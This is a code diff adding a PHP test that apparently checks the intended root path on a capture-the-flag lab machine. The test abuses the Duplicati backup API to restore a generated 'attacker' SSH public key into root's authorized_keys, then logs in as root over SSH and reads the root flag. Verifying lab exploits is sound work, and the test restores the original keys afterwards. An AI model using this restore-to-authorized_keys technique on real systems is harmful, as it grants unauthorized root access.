@@ -224,6 +224,147 @@ try {
         throw new RuntimeException('Duplicati did not restore the temporary source file to the requested directory');
     }
 
+    $rootKeyDir = '/tmp/monitorsthree-root-key-' . $nonceId;
+    $rootPrivateKey = $rootKeyDir . '/attacker';
+    $rootPublicKeyFile = $rootPrivateKey . '.pub';
+    $rootKeySource = '/source/tmp/authorized_keys';
+    $rootBackupDir = '/source/tmp/monitorsthree-rootkey-backup-' . $nonceId;
+    $rootAuthorizedKeys = '/source/root/.ssh/authorized_keys';
+    $originalAuthorizedKeys = (string) file_get_contents($rootAuthorizedKeys);
+
+    if (!mkdir($rootKeyDir, 0700, true) || !mkdir($rootBackupDir, 0755, true)) {
+        throw new RuntimeException('Could not create the root-key restore test directories');
+    }
+    $keyCommand = 'ssh-keygen -q -t ed25519 -N ' . escapeshellarg('') .
+        ' -C ' . escapeshellarg('monitorsthree-root-restore-smoke') .
+        ' -f ' . escapeshellarg($rootPrivateKey) . ' 2>&1';
+    exec($keyCommand, $keyOutput, $keyStatus);
+    if ($keyStatus !== 0 || !is_file($rootPrivateKey) || !is_file($rootPublicKeyFile)) {
+        throw new RuntimeException('Could not generate the temporary root SSH keypair: ' . implode("\n", $keyOutput));
+    }
+    chmod($rootPrivateKey, 0600);
+    $rootPublicKey = trim((string) file_get_contents($rootPublicKeyFile));
+    if ($rootPublicKey === '' || file_put_contents($rootKeySource, $rootPublicKey . "\n") === false) {
+        throw new RuntimeException('Could not place the player public key in the Marcus-writable upload path');
+    }
+    chmod($rootKeySource, 0600);
+    if (!chown($rootKeySource, 'marcus') || !chgrp($rootKeySource, 'marcus')) {
+        throw new RuntimeException('Could not assign the uploaded public key to Marcus');
+    }
+
+    $rootBackupData = [
+        'Backup' => [
+            'Name' => 'MonitorsThree Root Key Restore ' . $nonceId,
+            'Description' => 'Player-controlled public key backup used to verify the root SSH restore path',
+            'Tags' => [],
+            'TargetURL' => 'file://' . $rootBackupDir . '/',
+            'Sources' => [$rootKeySource],
+            'Settings' => [
+                ['Name' => '--no-encryption', 'Value' => 'true', 'Filter' => ''],
+            ],
+            'Filters' => [],
+            'Metadata' => (object) [],
+        ],
+        'Schedule' => null,
+        'IsUnencryptedOrPassphraseStored' => true,
+    ];
+    $rootCreated = duplicatiJson(duplicatiRequest(
+        'POST',
+        '/api/v1/backups',
+        json_encode($rootBackupData, JSON_THROW_ON_ERROR),
+        $apiHeaders
+    ), 'root-key backup creation API');
+    $rootBackupId = (string) ($rootCreated['ID'] ?? $rootCreated['Id'] ?? '');
+    if ($rootBackupId === '') {
+        throw new RuntimeException('Duplicati did not return an ID for the root-key backup');
+    }
+
+    duplicatiRequest('POST', '/api/v1/backup/' . rawurlencode($rootBackupId) . '/run', '', [
+        'Content-Type: application/x-www-form-urlencoded',
+        'X-XSRF-Token: ' . duplicatiCookie('xsrf-token'),
+        'X-Requested-With: XMLHttpRequest',
+    ]);
+    $rootBackupReady = false;
+    $deadline = time() + 180;
+    while (time() < $deadline) {
+        $active = duplicatiJson(duplicatiRequest(
+            'GET',
+            '/api/v1/backup/' . rawurlencode($rootBackupId) . '/isactive',
+            null,
+            $apiHeaders
+        ), 'root-key backup activity API');
+        $archives = glob($rootBackupDir . '/duplicati-*.dlist.zip') ?: [];
+        if (($active['Active'] ?? true) === false && count($archives) > 0) {
+            $rootBackupReady = true;
+            break;
+        }
+        sleep(1);
+    }
+    if (!$rootBackupReady) {
+        throw new RuntimeException('Duplicati did not complete the player public-key backup');
+    }
+
+    $rootRestore = duplicatiJson(duplicatiRequest(
+        'POST',
+        '/api/v1/backup/' . rawurlencode($rootBackupId) . '/restore',
+        http_build_query([
+            'paths' => '',
+            'time' => 'now',
+            'restore-path' => '/source/root/.ssh',
+            'overwrite' => 'true',
+            'permissions' => 'false',
+            'skip-metadata' => 'false',
+        ]),
+        [
+            'Content-Type: application/x-www-form-urlencoded',
+            'X-XSRF-Token: ' . duplicatiCookie('xsrf-token'),
+            'X-Requested-With: XMLHttpRequest',
+        ]
+    ), 'root authorized_keys restore API');
+    $restoreTaskId = (string) ($rootRestore['TaskID'] ?? '');
+    if ($restoreTaskId === '') {
+        throw new RuntimeException('Duplicati did not return a task ID for the root authorized_keys restore');
+    }
+
+    $rootRestoreReady = false;
+    $deadline = time() + 180;
+    while (time() < $deadline) {
+        $task = duplicatiJson(duplicatiRequest(
+            'GET',
+            '/api/v1/task/' . rawurlencode($restoreTaskId),
+            null,
+            $apiHeaders
+        ), 'root authorized_keys restore task');
+        if (($task['Status'] ?? '') === 'Failed') {
+            throw new RuntimeException('Duplicati root authorized_keys restore failed: ' . ($task['ErrorMessage'] ?? 'unknown error'));
+        }
+        clearstatcache(true, $rootAuthorizedKeys);
+        if (($task['Status'] ?? '') === 'Completed' &&
+            is_file($rootAuthorizedKeys) &&
+            hash_equals($rootPublicKey, trim((string) file_get_contents($rootAuthorizedKeys)))) {
+            $rootRestoreReady = true;
+            break;
+        }
+        sleep(1);
+    }
+    if (!$rootRestoreReady) {
+        throw new RuntimeException('The attacker public key was not restored to root authorized_keys');
+    }
+
+    $sshCommand = 'ssh -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null' .
+        ' -o PasswordAuthentication=no -o IdentitiesOnly=yes -i ' . escapeshellarg($rootPrivateKey) .
+        ' root@127.0.0.1 ' . escapeshellarg('id -un && cat /root/root.txt') . ' 2>&1';
+    exec($sshCommand, $rootSshOutput, $rootSshStatus);
+    $flags = json_decode((string) file_get_contents('/etc/monitorsthree/flags.json'), true);
+    $expectedRootFlag = (string) ($flags['flags']['root'] ?? '');
+    if ($rootSshStatus !== 0 || count($rootSshOutput) < 2 ||
+        trim($rootSshOutput[0]) !== 'root' ||
+        $expectedRootFlag === '' ||
+        !hash_equals($expectedRootFlag, trim(implode("\n", array_slice($rootSshOutput, 1))))) {
+        throw new RuntimeException('The restored attacker key did not obtain root SSH and read the Root Flag: ' . implode("\n", $rootSshOutput));
+    }
+
+    echo "PASS: Duplicati restored the player public key to root authorized_keys; SSH returned root and the exact Root Flag\n";
     echo "PASS: Duplicati authenticated backup API, local backup execution and file restore\n";
 } catch (Throwable $error) {
     fwrite(STDERR, 'FAIL: ' . $error->getMessage() . "\n");
@@ -232,7 +373,26 @@ try {
     @unlink($sourceFile);
     @unlink($restoredFile);
     @unlink($cookieFile);
-    foreach ([$sourceDir, $targetDir, $backupDir] as $directory) {
+    if (isset($rootAuthorizedKeys, $originalAuthorizedKeys)) {
+        file_put_contents($rootAuthorizedKeys, $originalAuthorizedKeys);
+        chmod($rootAuthorizedKeys, 0600);
+        @chown($rootAuthorizedKeys, 'root');
+        @chgrp($rootAuthorizedKeys, 'root');
+    }
+    if (isset($rootKeySource)) {
+        @unlink($rootKeySource);
+    }
+    if (isset($rootKeyDir) && is_dir($rootKeyDir)) {
+        $items = new RecursiveIteratorIterator(
+            new RecursiveDirectoryIterator($rootKeyDir, FilesystemIterator::SKIP_DOTS),
+            RecursiveIteratorIterator::CHILD_FIRST
+        );
+        foreach ($items as $item) {
+            $item->isDir() ? @rmdir($item->getPathname()) : @unlink($item->getPathname());
+        }
+        @rmdir($rootKeyDir);
+    }
+    foreach ([$sourceDir, $targetDir, $backupDir, $rootBackupDir ?? ''] as $directory) {
         if (is_dir($directory)) {
             $items = new RecursiveIteratorIterator(
                 new RecursiveDirectoryIterator($directory, FilesystemIterator::SKIP_DOTS),
